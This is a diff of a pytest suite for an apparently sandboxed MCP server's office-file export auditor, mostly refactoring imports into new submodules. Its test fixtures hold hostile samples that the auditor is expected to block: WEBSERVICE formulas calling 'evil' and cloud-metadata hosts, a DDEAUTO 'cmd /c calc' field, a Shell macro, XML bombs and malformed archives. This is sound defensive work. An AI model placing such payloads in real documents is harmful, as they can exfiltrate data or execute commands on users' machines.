 
 
 @pytest.mark.asyncio
@@ -754,6 +781,7 @@ async def test_v4_real_export_tool_streaming_memory_xlsb_nested_and_word_charts(
     import pandas as pd
     from mcp.types import TextContent
     from sandbox_mcp import server as srv_mod
+    from sandbox_mcp.tools import exporting
 
     files: dict[str, bytes] = {}
     exported: list[str] = []
@@ -837,7 +865,7 @@ async def test_v4_real_export_tool_streaming_memory_xlsb_nested_and_word_charts(
         return bool(res.is_error), txt
 
     clean_p = tmp_path / "clean.xlsx"
-    ch.write_excel(str(clean_p), {"S1": [{"A": 1, "B": 2}]})
+    excel_report.write_excel(str(clean_p), {"S1": [{"A": 1, "B": 2}]})
     clean_xlsx = clean_p.read_bytes()
 
     ns = "http://schemas.openxmlformats.org/spreadsheetml/2006/main"
@@ -1006,7 +1034,7 @@ async def test_v4_real_export_tool_streaming_memory_xlsb_nested_and_word_charts(
     is_err, msg = await _call_export("crafted_20mb.xlsx")
     assert not is_err, f"clean 20 MB XML workbook blocked: {msg}"
     with monkeypatch.context() as m:
-        m.setattr(srv_mod, "_EXPORT_AUDIT_TIMEOUT_SECONDS", 240.0)
+        m.setattr(exporting, "_EXPORT_AUDIT_TIMEOUT_SECONDS", 240.0)
         tracemalloc.start()
         try:
             is_err, msg = await _call_export("crafted_20mb.xlsx")
@@ -1019,7 +1047,7 @@ async def test_v4_real_export_tool_streaming_memory_xlsb_nested_and_word_charts(
     rng = random.Random(7)
     big_df = pd.DataFrame({f"C{i}": [rng.random() for _ in range(18_000)] for i in range(12)})
     p18 = tmp_path / "rand18k_export.xlsx"
-    ch.write_excel(str(p18), {"Data": big_df})
+    excel_report.write_excel(str(p18), {"Data": big_df})
     files["rand18k.xlsx"] = p18.read_bytes()
     is_err, msg = await _call_export("rand18k.xlsx")
     assert not is_err, f"18k x 12 random float export blocked: {msg}"
@@ -1046,18 +1074,18 @@ async def test_v5_audit_polyglots_oom_xlsb_v7tar_docprops_and_streaming(tmp_path
     from types import SimpleNamespace
 
     from mcp.types import TextContent
-    from sandbox_mcp import office
     from sandbox_mcp import server as srv_mod
+    from sandbox_mcp.office.formulas import safety
 
     assert (
-        ch.Formula("=LET(x,{1,2},y,3,SUM(x)+y)").expr
+        cells.Formula("=LET(x,{1,2},y,3,SUM(x)+y)").expr
         == "=_xlfn.LET(_xlpm.x,{1,2},_xlpm.y,3,SUM(_xlpm.x)+_xlpm.y)"
     )
-    assert ch.Formula("=LET(é,1,é+2)").expr == "=_xlfn.LET(_xlpm.é,1,_xlpm.é+2)"
-    assert office.is_safe_excel_formula("=_xlfn.LET(_xlpm.x,{1,2},_xlpm.y,3,SUM(_xlpm.x)+_xlpm.y)")
+    assert cells.Formula("=LET(é,1,é+2)").expr == "=_xlfn.LET(_xlpm.é,1,_xlpm.é+2)"
+    assert safety.is_safe_excel_formula("=_xlfn.LET(_xlpm.x,{1,2},_xlpm.y,3,SUM(_xlpm.x)+_xlpm.y)")
 
     ren_path = tmp_path / "renamed_da.xlsx"
-    ren_rep = ch.ExcelReport("Ren")
+    ren_rep = excel_report.ExcelReport("Ren")
     ren_ws = ren_rep.add_sheet("Draft")
     ren_rep.add_table(
         ren_ws,
@@ -1149,7 +1177,7 @@ async def test_v5_audit_polyglots_oom_xlsb_v7tar_docprops_and_streaming(tmp_path
         return bool(res.is_error), txt
 
     clean_p = tmp_path / "clean_v5.xlsx"
-    ch.write_excel(str(clean_p), {"S1": [{"A": 1, "B": 2}]})
+    excel_report.write_excel(str(clean_p), {"S1": [{"A": 1, "B": 2}]})
     clean_xlsx = clean_p.read_bytes()
 
     ns = "http://schemas.openxmlformats.org/spreadsheetml/2006/main"
@@ -1492,7 +1520,7 @@ async def test_v6_audit_tar_metadata_xml_oom_speed_cancel_nested_and_lows(tmp_pa
         return bool(res.is_error), txt
 
     clean_p = tmp_path / "clean_v6.xlsx"
-    ch.write_excel(str(clean_p), {"S1": [{"A": 1, "B": 2}]})
+    excel_report.write_excel(str(clean_p), {"S1": [{"A": 1, "B": 2}]})
 
     ns = "http://schemas.openxmlformats.org/spreadsheetml/2006/main"
     evil_sheet = f'<worksheet xmlns="{ns}"><sheetData><row r="1"><c r="A1"><f>WEBSERVICE("http://169.254.169.254")</f></c></row></sheetData></worksheet>'.encode()
@@ -1777,8 +1805,9 @@ async def test_v7_audit_sparse_linear_xml_bombs_ods_svg_zip_layout_and_lows(tmp_
     from types import SimpleNamespace
 
     from mcp.types import TextContent
-    from sandbox_mcp import office
     from sandbox_mcp import server as srv_mod
+    from sandbox_mcp.export_checks import workspace_archives
+    from sandbox_mcp.office.zip_files import checking
 
     files: dict[str, bytes] = {}
     exported: list[str] = []
@@ -2111,9 +2140,9 @@ async def test_v7_audit_sparse_linear_xml_bombs_ods_svg_zip_layout_and_lows(tmp_
         ti2 = tarfile.TarInfo("b.gz")
         ti2.size = len(gz_sig)
         tf.addfile(ti2, io.BytesIO(gz_sig))
-    blk_snap, _, _ = srv_mod._inspect_tar_gz(snap_buf.getvalue())
+    blk_snap, _, _ = workspace_archives._inspect_tar_gz(snap_buf.getvalue())
     assert blk_snap is None, f"L-4 benign snapshot falsely blocked: {blk_snap}"
-    assert office.validate_office_input_bounds is not None
+    assert checking.validate_office_input_bounds is not None
 
 
 @pytest.mark.asyncio
@@ -2125,8 +2154,8 @@ async def test_v8_audit_svg_rel_xml_forward_pax_zip_cd_snapshot_markup_and_ods()
     import zipfile
     import zlib
 
-    from sandbox_mcp import office
-    from sandbox_mcp import server as srv_mod
+    from sandbox_mcp.export_checks import archive_audit, tar_headers, workspace_archives, zip_xml
+    from sandbox_mcp.office.zip_files import checking
 
     h1_buf = io.BytesIO()
     with zipfile.ZipFile(h1_buf, "w", compression=zipfile.ZIP_DEFLATED) as zf:
@@ -2168,7 +2197,7 @@ async def test_v8_audit_svg_rel_xml_forward_pax_zip_cd_snapshot_markup_and_ods()
             '<worksheet xmlns="http://schemas.openxmlformats.org/spreadsheetml/2006/main">'
             '<sheetData><row r="1"><c r="A1"><f>WEBSERVICE("http://evil/x")</f></c></row></sheetData></worksheet>',
         )
-    assert srv_mod._audit_exported_archive(h1_buf.getvalue(), True) is not None
+    assert archive_audit._audit_exported_archive(h1_buf.getvalue(), True) is not None
 
     for bomb_xml in (
         b"<worksheet><!-- <![CDATA[ " + b"x" * 1000 + b" --><c " + b'a0=">" ' * 30_000 + b"/></worksheet>",
@@ -2179,14 +2208,14 @@ async def test_v8_audit_svg_rel_xml_forward_pax_zip_cd_snapshot_markup_and_ods()
         with zipfile.ZipFile(zb, "w", compression=zipfile.ZIP_STORED) as zf:
             zf.writestr("[Content_Types].xml", "<Types/>")
             zf.writestr("xl/worksheets/sheet1.xml", bomb_xml)
-        assert srv_mod._audit_exported_archive(zb.getvalue(), True) is not None
+        assert archive_audit._audit_exported_archive(zb.getvalue(), True) is not None
 
     big_comment_xml = b"<worksheet><!-- " + (b"a < b " * 25_000) + b" --><sheetData/></worksheet>"
     zb_ok = io.BytesIO()
     with zipfile.ZipFile(zb_ok, "w", compression=zipfile.ZIP_DEFLATED) as zf:
         zf.writestr("[Content_Types].xml", "<Types/>")
         zf.writestr("xl/worksheets/sheet1.xml", big_comment_xml)
-    assert srv_mod._audit_exported_archive(zb_ok.getvalue(), True) is None
+    assert archive_audit._audit_exported_archive(zb_ok.getvalue(), True) is None
 
     def _pax_rec(k: str, v: str) -> bytes:
         body = f"{k}={v}\n".encode()
@@ -2213,9 +2242,12 @@ async def test_v8_audit_svg_rel_xml_forward_pax_zip_cd_snapshot_markup_and_ods()
         tb.write(ti2.tobuf(format=tarfile.PAX_FORMAT))
         tb.write(b"hi" + b"\x00" * 510 + b"\x00" * 1024)
         if is_global or b"size=0" in pax_bytes:
-            assert srv_mod._scan_payload(tb.getvalue()) is not None
+            assert zip_xml._scan_payload(tb.getvalue()) is not None
         else:
-            assert srv_mod._precheck_tar_bytes(tb.getvalue(), max_entries=100, max_entry_bytes=10_000) is None
+            assert (
+                tar_headers._precheck_tar_bytes(tb.getvalue(), max_entries=100, max_entry_bytes=10_000)
+                is None
+            )
 
     b_z = io.BytesIO()
     with zipfile.ZipFile(b_z, "w") as zf:
@@ -2225,7 +2257,7 @@ async def test_v8_audit_svg_rel_xml_forward_pax_zip_cd_snapshot_markup_and_ods()
     eocd_at = raw_z.rfind(b"PK\x05\x06")
     struct.pack_into("<HH", raw_z, eocd_at + 8, 1, 1)
     with pytest.raises(ValueError, match="central directory"):
-        office.validate_zip_pre_open(bytes(raw_z), max_entries=100)
+        checking.validate_zip_pre_open(bytes(raw_z), max_entries=100)
 
     secret_payload = b"hello world AKIAIOSFODNN7EXAMPLE"
     comp = zlib.compressobj(9, zlib.DEFLATED, -zlib.MAX_WBITS)
@@ -2257,7 +2289,7 @@ async def test_v8_audit_svg_rel_xml_forward_pax_zip_cd_snapshot_markup_and_ods()
         + fn
     )
     eocd_m2 = struct.pack("<4sHHHHIIH", b"PK\x05\x06", 0, 0, 1, 1, len(cd), len(lfh) + len(cdata), 0)
-    blk_m2 = srv_mod._scan_payload(lfh + cdata + cd + eocd_m2)
+    blk_m2 = zip_xml._scan_payload(lfh + cdata + cd + eocd_m2)
     assert blk_m2 is not None and "credential" in blk_m2.lower(), (
         f"M-2 ZIP truncated file_size bypassed: {blk_m2}"
     )
@@ -2268,14 +2300,14 @@ async def test_v8_audit_svg_rel_xml_forward_pax_zip_cd_snapshot_markup_and_ods()
         ti.uname = "AKIAIOSFODNN7EXAMPLE"
         ti.size = 2
         tf.addfile(ti, io.BytesIO(b"ok"))
-    blk_u, _, _ = srv_mod._inspect_tar_gz(st_uname.getvalue())
+    blk_u, _, _ = workspace_archives._inspect_tar_gz(st_uname.getvalue())
     assert blk_u is not None and "credential" in blk_u.lower()
     st_ok = io.BytesIO()
     with tarfile.open(fileobj=st_ok, mode="w:gz") as tf:
         ti = tarfile.TarInfo("ok.txt")
         ti.size = 2
         tf.addfile(ti, io.BytesIO(b"ok"))
-    blk_tr, _, _ = srv_mod._inspect_tar_gz(st_ok.getvalue() + b"AKIAIOSFODNN7EXAMPLE")
+    blk_tr, _, _ = workspace_archives._inspect_tar_gz(st_ok.getvalue() + b"AKIAIOSFODNN7EXAMPLE")
     assert blk_tr is not None
 
     for m3_blob in (
@@ -2286,10 +2318,10 @@ async def test_v8_audit_svg_rel_xml_forward_pax_zip_cd_snapshot_markup_and_ods()
         b"x" * (262_144 - 11) + b"AKIAIOSF<!-- c -->ODNN7EXAMPLE",
         b"x" * (262_144 - 1) + b"<b/>" + b"y",
     ):
-        res_m3 = srv_mod._scan_payload(m3_blob)
+        res_m3 = zip_xml._scan_payload(m3_blob)
         if b"AKIA" in m3_blob:
             assert res_m3 is not None and "credential" in res_m3.lower(), f"M-3 missed: {m3_blob[:60]!r}"
-    assert srv_mod._scan_payload(b"&#" + b"9" * 5000 + b";") is None
+    assert zip_xml._scan_payload(b"&#" + b"9" * 5000 + b";") is None
 
     def _make_ods(body: str) -> bytes:
         ob = io.BytesIO()
@@ -2315,7 +2347,7 @@ async def test_v8_audit_svg_rel_xml_forward_pax_zip_cd_snapshot_markup_and_ods()
         "<table:database-source-sql/>",
         '<draw:image xlink:href="//evil/share/img.png"/>',
     ):
-        assert srv_mod._audit_exported_archive(_make_ods(evil_ods_body), True) is not None
+        assert archive_audit._audit_exported_archive(_make_ods(evil_ods_body), True) is not None
 
     fods_evil = (
         b'<?xml version="1.0" encoding="UTF-8"?>'
@@ -2325,7 +2357,7 @@ async def test_v8_audit_svg_rel_xml_forward_pax_zip_cd_snapshot_markup_and_ods()
         b'<table:table-cell table:formula="of:=WEBSERVICE(&quot;http://evil&quot;)"/>'
         b"</table:table-row></table:table></office:spreadsheet></office:body></office:document>"
     )
-    assert srv_mod._audit_exported_archive(fods_evil, True) is not None
+    assert archive_audit._audit_exported_archive(fods_evil, True) is not None
 
     good_ods = _make_ods(
         '<table:content-validations><table:content-validation table:name="v1" table:condition="of:cell-content-is-in-list(&quot;A#1&quot;;&quot;B#2&quot;)"/></table:content-validations>'
@@ -2339,7 +2371,7 @@ async def test_v8_audit_svg_rel_xml_forward_pax_zip_cd_snapshot_markup_and_ods()
         "</table:table-row></table:table>"
         '<table:named-expressions><table:named-range table:name="MyRange" table:cell-range-address="$Sheet-1.$A$1:.$A$5"/></table:named-expressions>'
     )
-    assert srv_mod._audit_exported_archive(good_ods, True) is None
+    assert archive_audit._audit_exported_archive(good_ods, True) is None
 
 
 async def test_v9_audit_utf16_zip64_deflate_odf_docx_math_snapshot_and_markup() -> None:
@@ -2350,8 +2382,9 @@ async def test_v9_audit_utf16_zip64_deflate_odf_docx_math_snapshot_and_markup() 
     import tarfile
     import zipfile
 
-    from sandbox_mcp import office as office_mod
-    from sandbox_mcp import server as srv_mod
+    from sandbox_mcp.export_checks import archive_audit, tar_headers, workspace_archives, zip_xml
+    from sandbox_mcp.office.audit import xml_guard
+    from sandbox_mcp.office.zip_files import end_record
 
     u16_payload = (
         '<?xml version="1.0" encoding="UTF-16"?><worksheet>'
@@ -2360,12 +2393,12 @@ async def test_v9_audit_utf16_zip64_deflate_odf_docx_math_snapshot_and_markup() 
         + " ".join(f'a{i}=""' for i in range(25_000))
         + "/></worksheet>"
     ).encode("utf-16")
-    g_u16 = office_mod._SafeXmlGuardStream(io.BytesIO(u16_payload))
+    g_u16 = xml_guard._SafeXmlGuardStream(io.BytesIO(u16_payload))
     with pytest.raises(ValueError, match="oversized XML tag"):
         while g_u16.read(65_536):
             pass
     ok_u16 = '<?xml version="1.0" encoding="UTF-16"?><worksheet><sheetData/></worksheet>'.encode("utf-16")
-    g_ok = office_mod._SafeXmlGuardStream(io.BytesIO(ok_u16))
+    g_ok = xml_guard._SafeXmlGuardStream(io.BytesIO(ok_u16))
     assert b"".join(iter(lambda: g_ok.read(65_536), b"")) == ok_u16
 
     zb = io.BytesIO()
@@ -2376,7 +2409,7 @@ async def test_v9_audit_utf16_zip64_deflate_odf_docx_math_snapshot_and_markup() 
     z64_eocd = struct.pack("<IQHHIIQQQQ", 0x06064B50, 44, 45, 45, 0, 0, 1, 1, 10, 0)
     z64_loc = struct.pack("<IIQI", 0x07064B50, 0, eocd_pos, 1)
     poly_z64 = raw_z[:eocd_pos] + z64_eocd + z64_loc + raw_z[eocd_pos:]
-    assert office_mod.find_zip_eocd(poly_z64) is None
+    assert end_record.find_zip_eocd(poly_z64) is None
 
     csv_buf = io.BytesIO()
     with tarfile.open(fileobj=csv_buf, mode="w:gz") as tf:
@@ -2384,14 +2417,14 @@ async def test_v9_audit_utf16_zip64_deflate_odf_docx_math_snapshot_and_markup() 
         ti = tarfile.TarInfo("matrix.csv")
         ti.size = len(big_csv)
         tf.addfile(ti, io.BytesIO(big_csv))
-    assert srv_mod._scan_tar_gz(csv_buf.getvalue()) is None
+    assert workspace_archives._scan_tar_gz(csv_buf.getvalue()) is None
 
     z_m4 = io.BytesIO()
     with zipfile.ZipFile(z_m4, "w", compression=zipfile.ZIP_DEFLATED) as zf:
         zf.writestr("empty.txt", b"")
         zf.writestr("zeros_262165.bin", b"\x00" * 262_165)
         zf.writestr("zeros_262300.bin", b"\x00" * 262_300)
-    assert srv_mod._scan_payload(z_m4.getvalue()) is None
+    assert zip_xml._scan_payload(z_m4.getvalue()) is None
     with zipfile.ZipFile(io.BytesIO(z_m4.getvalue()), "r") as zf:
         empty_info = zf.getinfo("empty.txt")
     fn_b = b"empty.xml"
@@ -2404,7 +2437,7 @@ async def test_v9_audit_utf16_zip64_deflate_odf_docx_math_snapshot_and_markup() 
     )
     eocd = struct.pack("<IHHHHIIH", 0x06054B50, 0, 0, 1, 1, len(cd), len(lfh), 0)
     zero_raw_zip = lfh + cd + eocd
-    assert srv_mod._scan_payload(zero_raw_zip) is None
+    assert zip_xml._scan_payload(zero_raw_zip) is None
     assert empty_info.file_size == 0
 
     ods_real = io.BytesIO()
@@ -2433,7 +2466,7 @@ async def test_v9_audit_utf16_zip64_deflate_odf_docx_math_snapshot_and_markup() 
             "</table:table-row></table:table>"
             "</office:spreadsheet></office:body></office:document-content>",
         )
-    assert srv_mod._audit_exported_archive(ods_real.getvalue(), True) is None
+    assert archive_audit._audit_exported_archive(ods_real.getvalue(), True) is None
 
     fods_stub_ok = (
         b'<?xml version="1.0" encoding="UTF-8"?>'
@@ -2445,12 +2478,12 @@ async def test_v9_audit_utf16_zip64_deflate_odf_docx_math_snapshot_and_markup() 
         b"</office:script></office:scripts>"
         b"<office:body><office:spreadsheet/></office:body></office:document>"
     )
-    assert srv_mod._audit_exported_archive(fods_stub_ok, True) is None
+    assert archive_audit._audit_exported_archive(fods_stub_ok, True) is None
     fods_macro_evil = fods_stub_ok.replace(
         b'<ooo:library-embedded ooo:name="Standard"/>',
         b'<ooo:library-embedded ooo:name="Standard"><ooo:module ooo:name="M1"><ooo:source-code>Shell("id")</ooo:source-code></ooo:module></ooo:library-embedded>',
     )
-    assert srv_mod._audit_exported_archive(fods_macro_evil, True) is not None
+    assert archive_audit._audit_exported_archive(fods_macro_evil, True) is not None
 
     for evil_odf_frag in (
         "<calcext:conditional-formats><calcext:conditional-format><calcext:condition calcext:value=\"of:cell-content()=['a&quot;b'.A1]&amp;WEBSERVICE([.B1]&amp;&quot;&quot;)\"/></calcext:conditional-format></calcext:conditional-formats>",
@@ -2471,7 +2504,7 @@ async def test_v9_audit_utf16_zip64_deflate_odf_docx_math_snapshot_and_markup() 
                 'xmlns:calcext="urn:org:documentfoundation:names:experimental:calc:xmlns:calcext:1.0">'
                 f"<office:body><office:spreadsheet>{evil_odf_frag}</office:spreadsheet></office:body></office:document-content>",
             )
-        assert srv_mod._audit_exported_archive(ob.getvalue(), True) is not None
+        assert archive_audit._audit_exported_archive(ob.getvalue(), True) is not None
 
     docx_math = io.BytesIO()
     with zipfile.ZipFile(docx_math, "w") as zf:
@@ -2497,7 +2530,7 @@ async def test_v9_audit_utf16_zip64_deflate_odf_docx_math_snapshot_and_markup() 
             'xmlns:m="http://schemas.openxmlformats.org/officeDocument/2006/math">'
             f"<w:body><w:p><m:oMath><m:f><m:num>{math_runs}</m:num><m:den><m:r><m:t>y</m:t></m:r></m:den></m:f></m:oMath></w:p></w:body></w:document>",
         )
-    assert srv_mod._audit_exported_archive(docx_math.getvalue(), True) is None
+    assert archive_audit._audit_exported_archive(docx_math.getvalue(), True) is None
 
     docx_hdr_svg = io.BytesIO()
     with zipfile.ZipFile(docx_hdr_svg, "w") as zf:
@@ -2530,21 +2563,21 @@ async def test_v9_audit_utf16_zip64_deflate_odf_docx_math_snapshot_and_markup() 
             '<w:hdr xmlns:w="http://schemas.openxmlformats.org/wordprocessingml/2006/main">'
             '<w:p><w:fldSimple w:instr="DDEAUTO cmd /c calc"/></w:p></w:hdr>',
         )
-    assert srv_mod._audit_exported_archive(docx_hdr_svg.getvalue(), True) is not None
+    assert archive_audit._audit_exported_archive(docx_hdr_svg.getvalue(), True) is not None
 
-    bad_pax_len_err, _ = srv_mod._parse_pax_records(
+    bad_pax_len_err, _ = tar_headers._parse_pax_records(
         b"9" * 5000 + b" x=1\n", is_global=False, max_entry_bytes=10_000_000
     )
     assert bad_pax_len_err is not None
-    bad_pax_sz_err, _ = srv_mod._parse_pax_records(
+    bad_pax_sz_err, _ = tar_headers._parse_pax_records(
         b"5009 size=" + b"9" * 5000 + b"\n", is_global=False, max_entry_bytes=10_000_000
     )
     assert bad_pax_sz_err is not None
-    assert srv_mod._scan_payload(b'<?xml version="1.0" encoding="undefined"?><a/>') is None
-    assert srv_mod._scan_payload(b'<?xml version="1.0" encoding="idna"?><a/>') is None
-    assert srv_mod._scan_payload(gzip.compress(b'<?xml version="1.0" encoding="idna"?><a/>')) is None
+    assert zip_xml._scan_payload(b'<?xml version="1.0" encoding="undefined"?><a/>') is None
+    assert zip_xml._scan_payload(b'<?xml version="1.0" encoding="idna"?><a/>') is None
+    assert zip_xml._scan_payload(gzip.compress(b'<?xml version="1.0" encoding="idna"?><a/>')) is None
 
-    assert "credential" in (srv_mod._scan_payload(b'AKIAIOSF<b title="<a">ODNN7EXAMPLE" >') or "")
+    assert "credential" in (zip_xml._scan_payload(b'AKIAIOSF<b title="<a">ODNN7EXAMPLE" >') or "")
 
 
 def test_v10_audit_utf16_zip64_charrefs_odf_and_attr_formulas(tmp_path: Path) -> None:
@@ -2563,12 +2596,14 @@ def test_v10_audit_utf16_zip64_charrefs_odf_and_attr_formulas(tmp_path: Path) ->
     import tarfile
     import zipfile
 
-    from sandbox_mcp import office
-    from sandbox_mcp import server as srv_mod
+    from sandbox_mcp.export_checks import archive_audit, workspace_archives, zip_xml
+    from sandbox_mcp.office.audit import flat_odf, xml_guard
+    from sandbox_mcp.office.formulas import safety
+    from sandbox_mcp.office.zip_files import checking, end_record
 
     u16_doctype = ("<?a " + "\u0100" * 60 + "?><!DOCTYPE x><worksheet/>").encode("utf-16-le")
     with pytest.raises(ValueError, match="DOCTYPE"):
-        g = office._SafeXmlGuardStream(io.BytesIO(u16_doctype))
+        g = xml_guard._SafeXmlGuardStream(io.BytesIO(u16_doctype))
         while g.read(65_536):
             pass
     u16_bomb = (
@@ -2579,7 +2614,7 @@ def test_v10_audit_utf16_zip64_charrefs_odf_and_attr_formulas(tmp_path: Path) ->
         + "/></worksheet>"
     ).encode("utf-16-le")
     with pytest.raises(ValueError, match="oversized XML tag"):
-        g = office._SafeXmlGuardStream(io.BytesIO(u16_bomb))
+        g = xml_guard._SafeXmlGuardStream(io.BytesIO(u16_bomb))
         while g.read(65_536):
             pass
 
@@ -2593,13 +2628,13 @@ def test_v10_audit_utf16_zip64_charrefs_odf_and_attr_formulas(tmp_path: Path) ->
     z64_eocd = struct.pack("<IQHHIIQQQQ", 0x06064B50, 44, 45, 45, 0, 0, ed, et, cd_sz, cd_off)
     z64_loc = struct.pack("<IIQI", 0x07064B50, 0, z64_off, 1)
     valid_z64 = raw_z[:eocd_pos] + z64_eocd + z64_loc + raw_z[eocd_pos:]
-    assert office.find_zip_eocd(valid_z64) is not None
-    office.validate_office_input_bounds(valid_z64)
-    assert srv_mod._scan_payload(valid_z64) is None
-    assert srv_mod._audit_exported_archive(valid_z64, False) is None
+    assert end_record.find_zip_eocd(valid_z64) is not None
+    checking.validate_office_input_bounds(valid_z64)
+    assert zip_xml._scan_payload(valid_z64) is None
+    assert archive_audit._audit_exported_archive(valid_z64, False) is None
     bad_z64_eocd = struct.pack("<IQHHIIQQQQ", 0x06064B50, 44, 45, 45, 0, 0, 0, 0, cd_sz, cd_off)
     bad_z64 = raw_z[:eocd_pos] + bad_z64_eocd + z64_loc + raw_z[eocd_pos:]
-    assert office.find_zip_eocd(bad_z64) is None
+    assert end_record.find_zip_eocd(bad_z64) is None
 
     for secret_payload in (
         b"&#x0000000041;KIAIOSFODNN7EXAMPLE",
@@ -2607,7 +2642,7 @@ def test_v10_audit_utf16_zip64_charrefs_odf_and_attr_formulas(tmp_path: Path) ->
         b"&#" + b"0" * 100 + b"65;KIAIOSFODNN7EXAMPLE",
         b'AKIAIOSF<b title="\n<a">ODNN7EXAMPLE" >',
     ):
-        assert "credential" in (srv_mod._scan_payload(secret_payload) or ""), f"missed: {secret_payload!r}"
+        assert "credential" in (zip_xml._scan_payload(secret_payload) or ""), f"missed: {secret_payload!r}"
 
     many_nr = (
         '<office:document-content xmlns:office="urn:oasis:names:tc:opendocument:xmlns:office:1.0" '
@@ -2626,7 +2661,7 @@ def test_v10_audit_utf16_zip64_charrefs_odf_and_attr_formulas(tmp_path: Path) ->
             '<manifest:manifest xmlns:manifest="urn:oasis:names:tc:opendocument:xmlns:manifest:1.0"/>',
         )
         zf.writestr("content.xml", many_nr)
-    assert srv_mod._audit_exported_archive(nr_buf.getvalue(), True) is not None
+    assert archive_audit._audit_exported_archive(nr_buf.getvalue(), True) is not None
 
     evil_fods = (
         b'<?xml version="1.0" encoding="UTF-8"?>'
@@ -2637,13 +2672,13 @@ def test_v10_audit_utf16_zip64_charrefs_odf_and_attr_formulas(tmp_path: Path) ->
         b'<table:table-cell table:formula="of:=WEBSERVICE(&quot;http://evil/&quot;)"/>'
         b"</table:table-row></table:table></office:spreadsheet></office:body></office:document>"
     )
-    assert office.looks_like_flat_odf_bytes(evil_fods)
-    assert srv_mod._audit_exported_archive(evil_fods, False) is not None
-    assert srv_mod._audit_exported_archive(gzip.compress(evil_fods), False) is not None
+    assert flat_odf.looks_like_flat_odf_bytes(evil_fods)
+    assert archive_audit._audit_exported_archive(evil_fods, False) is not None
+    assert archive_audit._audit_exported_archive(gzip.compress(evil_fods), False) is not None
     z_fods = io.BytesIO()
     with zipfile.ZipFile(z_fods, "w") as zf:
         zf.writestr("report.xml", evil_fods)
-    assert srv_mod._audit_exported_archive(z_fods.getvalue(), False) is not None
+    assert archive_audit._audit_exported_archive(z_fods.getvalue(), False) is not None
     evil_fodt = (
         b'<office:document xmlns:office="urn:oasis:names:tc:opendocument:xmlns:office:1.0" '
         b'xmlns:script="urn:oasis:names:tc:opendocument:xmlns:script:1.0" '
@@ -2655,7 +2690,7 @@ def test_v10_audit_utf16_zip64_charrefs_odf_and_attr_formulas(tmp_path: Path) ->
         b"</ooo:library-embedded></ooo:libraries></office:script></office:scripts>"
         b"<office:body><office:text/></office:body></office:document>"
     )
-    assert srv_mod._audit_exported_archive(evil_fodt, True) is not None
+    assert archive_audit._audit_exported_archive(evil_fodt, True) is not None
 
     odt_buf = io.BytesIO()
     with zipfile.ZipFile(odt_buf, "w") as zf:
@@ -2680,7 +2715,7 @@ def test_v10_audit_utf16_zip64_charrefs_odf_and_attr_formulas(tmp_path: Path) ->
             "Pictures/chart.svg",
             '<!DOCTYPE svg PUBLIC "-//W3C//DTD SVG 1.1//EN" "http://www.w3.org/Graphics/SVG/1.1/DTD/svg11.dtd"><svg/>',
         )
-    assert srv_mod._audit_exported_archive(odt_buf.getvalue(), True) is None
+    assert archive_audit._audit_exported_archive(odt_buf.getvalue(), True) is None
 
     odp_buf = io.BytesIO()
     with zipfile.ZipFile(odp_buf, "w") as zf:
@@ -2700,7 +2735,7 @@ def test_v10_audit_utf16_zip64_charrefs_odf_and_attr_formulas(tmp_path: Path) ->
             '<presentation:event-listener script:event-name="dom:click" presentation:action="next-page"/>'
             "</office:presentation></office:body></office:document-content>",
         )
-    assert srv_mod._audit_exported_archive(odp_buf.getvalue(), True) is None
+    assert archive_audit._audit_exported_archive(odp_buf.getvalue(), True) is None
 
     for bad_odf_frag in (
         '<calcext:color-scale-entry calcext:type="formula" calcext:value="of:=WEBSERVICE(&quot;http://evil/&quot;)"/>',
@@ -2720,7 +2755,7 @@ def test_v10_audit_utf16_zip64_charrefs_odf_and_attr_formulas(tmp_path: Path) ->
                 'xmlns:calcext="urn:org:documentfoundation:names:experimental:calc:xmlns:calcext:1.0">'
                 f"<office:body><office:spreadsheet>{bad_odf_frag}</office:spreadsheet></office:body></office:document-content>",
             )
-        assert srv_mod._audit_exported_archive(ob.getvalue(), True) is not None, (
+        assert archive_audit._audit_exported_archive(ob.getvalue(), True) is not None, (
             f"missed ODF attr formula: {bad_odf_frag}"
         )
 
@@ -2746,7 +2781,7 @@ def test_v10_audit_utf16_zip64_charrefs_odf_and_attr_formulas(tmp_path: Path) ->
                 '<Types xmlns="http://schemas.openxmlformats.org/package/2006/content-types"/>',
             )
             zf.writestr(part_name, body_xml)
-        assert srv_mod._audit_exported_archive(xb.getvalue(), True) is not None, (
+        assert archive_audit._audit_exported_archive(xb.getvalue(), True) is not None, (
             f"missed XLSX attr formula: {part_name}"
         )
 
@@ -2762,7 +2797,7 @@ def test_v10_audit_utf16_zip64_charrefs_odf_and_attr_formulas(tmp_path: Path) ->
         "=RAWSUBTRACT(1,0.9)",
         "=WEEKNUM_OOO(A1,2)",
     ):
-        assert office.is_safe_excel_formula(safe_fn), f"safe function blocked: {safe_fn}"
+        assert safety.is_safe_excel_formula(safe_fn), f"safe function blocked: {safe_fn}"
 
     comp_csv = gzip.compress(("a,b,c\n" + "1,2,3\n" * 200_000).encode())
     snap_buf = io.BytesIO()
@@ -2770,7 +2805,7 @@ def test_v10_audit_utf16_zip64_charrefs_odf_and_attr_formulas(tmp_path: Path) ->
         ti = tarfile.TarInfo("data.csv.gz")
         ti.size = len(comp_csv)
         tf.addfile(ti, io.BytesIO(comp_csv))
-    blk_s, _, _ = srv_mod._inspect_tar_gz(snap_buf.getvalue())
+    blk_s, _, _ = workspace_archives._inspect_tar_gz(snap_buf.getvalue())
     assert blk_s is None, f"compressible nested .csv.gz blocked in snapshot: {blk_s}"
 
 
@@ -2793,8 +2828,9 @@ def test_v11_audit_xmlns_odf_decoy_cfvo_pivot_quadratic_and_lows(tmp_path: Path)
     import time
     import zipfile
 
-    from sandbox_mcp import office
-    from sandbox_mcp import server as srv_mod
+    from sandbox_mcp.export_checks import archive_audit, zip_xml
+    from sandbox_mcp.office.audit import xml_guard
+    from sandbox_mcp.office.zip_files import end_record
 
     ss_ns = "http://schemas.openxmlformats.org/spreadsheetml/2006/main"
 
@@ -2816,7 +2852,7 @@ def test_v11_audit_xmlns_odf_decoy_cfvo_pivot_quadratic_and_lows(tmp_path: Path)
         res = []
         for pfx in ("a", "b", "c"):
             raw_x = _make_xmlns_xlsx(pfx)
-            res.append(await asyncio.to_thread(srv_mod._audit_exported_archive, raw_x, True))
+            res.append(await asyncio.to_thread(archive_audit._audit_exported_archive, raw_x, True))
         return res
 
     seq_res = asyncio.run(_run_seq_xmlns())
@@ -2825,7 +2861,7 @@ def test_v11_audit_xmlns_odf_decoy_cfvo_pivot_quadratic_and_lows(tmp_path: Path)
     )
 
     single_tag_ns = _make_xmlns_xlsx("s", count_el=1, per_el=300)
